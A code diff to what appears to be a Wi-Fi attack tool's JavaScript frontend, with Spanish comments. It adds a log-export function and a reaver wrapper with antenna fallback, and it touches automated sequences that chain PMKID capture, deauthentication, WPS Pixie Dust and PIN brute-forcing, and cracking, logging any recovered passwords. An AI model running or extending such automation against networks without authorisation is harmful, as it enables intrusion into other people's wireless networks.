@@ -205,6 +205,18 @@ function log(msg, level = 'info') {
   console.log(line);
 }
 window.log = log;
+window.exportLogs = async function () {
+  const lines = _logHist.map((e) => e.line);
+  if (!lines.length) { log('[logs] no hay logs para exportar.', 'warn'); return false; }
+  try {
+    const r = await window.__invoke('export_console_log', { lines });
+    log('[logs] exportado a ' + (typeof r === 'string' ? r : (r && r.path) || r), 'ok');
+    return true;
+  } catch (e) {
+    log('[logs] export falló: ' + e, 'error');
+    return false;
+  }
+};
 window.__flushLog = _flushLog;
 window.__renderConsoleTail = _renderConsoleTail;
 
@@ -4328,7 +4340,7 @@ window.startAutoAttack = async function () {
       { n: '1/9 - PMKID (WSL2)', cmd: 'wsl_pmkid_capture', args: { iface: 'wlan0', channel: autoCh9 || 11, durationSecs: 60 }, bgId: null },
       { n: '2/9 - Wash (WSL2)', cmd: 'wsl_wash', args: { iface: 'wlan0', channel: autoCh9 || 11, durationSecs: 20 }, bgId: null },
       { n: '3/9 - Deauth (WSL2)', cmd: 'wsl_deauth', args: { iface: 'wlan0', bssid, count: 10, channel: autoCh9 || 11 }, bgId: null },
-      { n: '4/9 - Reaver (Linux)', cmd: 'linux_reaver', args: { bssid, channel: autoCh9 || 11, pin: null, pixie: false, seconds: 60 }, bgId: null },
+      { n: '4/9 - Reaver (Linux)', run: async () => (await linuxReaverAutomated({ bssid, channel: autoCh9 || 11, pin: null, pixie: false, seconds: 60 })).success, bgId: null },
       { n: '5/9 - Convertir/crack (Win)', cmd: 'list_crack_assets', args: {}, bgId: null }
     );
   } else {
@@ -4449,8 +4461,8 @@ window.startAutoAttack = async function () {
       if (inj.supported) {
         const npf = natGuid ? `NPF_{${natGuid}}` : iface;
         steps.push(
-          { n: 'RF - WPS Pixie Dust (Linux)', cmd: 'linux_reaver', args: { bssid, channel: autoCh9, pin: null, pixie: true, seconds: 60 }, bgId: `wpspix_${clean9}` },
-          { n: 'RF - WPS PIN Bruteforce (Linux)', cmd: 'linux_reaver', args: { bssid, channel: autoCh9, pin: null, pixie: false, seconds: 60 }, bgId: `wpsr_${clean9}` }
+          { n: 'RF - WPS Pixie Dust (Linux)', run: async () => (await linuxReaverAutomated({ bssid, channel: autoCh9 || 11, pin: null, pixie: true, seconds: 60 })).success, bgId: `wpspix_${clean9}` },
+          { n: 'RF - WPS PIN Bruteforce (Linux)', run: async () => (await linuxReaverAutomated({ bssid, channel: autoCh9 || 11, pin: null, pixie: false, seconds: 60 })).success, bgId: `wpsr_${clean9}` }
         );
         log('Inyección disponible: se añaden pasos WPS.', 'ok');
       } else {
@@ -5210,8 +5222,8 @@ window.simpleAttack = async function () {
         if (pixieRes && pixieRes.success) {
           window.flowResult && window.flowResult('🔑 WPS Pixie: ' + pixieRes.message + ' Se continúa con el handshake.');
         }
-        // Fase Linux automática: reaver en WSL2 con la antena RT73 (solo 2,4 GHz,
-        // que es lo que soporta esa radio). Config `linux.autoReaver` y
+        // Fase Linux automática: reaver en WSL2 (AIC si está disponible, RT73 si
+        // el AIC no lo está; solo 2,4 GHz). Config `linux.autoReaver` y
         // `linux.reaverSeconds`. Si devuelve PSK/PIN se reporta tal cual.
         const linuxCfg = (window._appConfig && window._appConfig.linux) || {};
         if (!window._simpleStop && !wpsHadPin && !wpsCancelled && linuxCfg.autoReaver !== false && ch && ch <= 14) {
@@ -5221,7 +5233,7 @@ window.simpleAttack = async function () {
           if (stopBtn) stopBtn.disabled = false;
           try {
             log('[linux] Fase Linux automática: reaver (Pixie) en WSL2, ' + lsecs + ' s…', 'info');
-            const lr = await window.__invoke('linux_reaver', { bssid, channel: ch, pin: null, pixie: true, seconds: lsecs });
+            const lr = await linuxReaverAutomated({ bssid, channel: ch, pin: null, pixie: true, seconds: lsecs });
             if (lr && lr.psk) {
               log('✅ Linux reaver: PSK ' + lr.psk, 'ok');
               cracked = true;
@@ -7011,6 +7023,19 @@ async function linuxClientsScanFallback(channel, seconds) {
     await linuxFallBackToRt73('AIC no usable en clientes');
     r = await window.__invoke('linux_clients_scan', { channel, seconds });
     if (r.success) log('[linux] clientes RT73 2,4 (AIC no usable).', 'warn');
+  }
+  return r;
+}
+
+// Reaver automático con fallback AIC→RT73 solo en 2,4 conocido (canal 1..14).
+// Canal 5 GHz nunca cae a RT73: si el AIC falla, se devuelve el error real.
+async function linuxReaverAutomated({ bssid, channel, pin, pixie, seconds }) {
+  const desired = await linuxCurrentAntenna();
+  let r = await window.__invoke('linux_reaver', { bssid, channel, pin: pin || null, pixie: !!pixie, seconds });
+  if (!r.success && desired === LINUX_AIC && linuxAntennaUnavailable(r) && channel > 0 && channel <= 14) {
+    await linuxFallBackToRt73('AIC no usable en reaver automatico');
+    r = await window.__invoke('linux_reaver', { bssid, channel, pin: pin || null, pixie: !!pixie, seconds });
+    if (r.success) log('[linux] reaver RT73 2,4 (AIC no usable).', 'warn');
   }
   return r;
 }
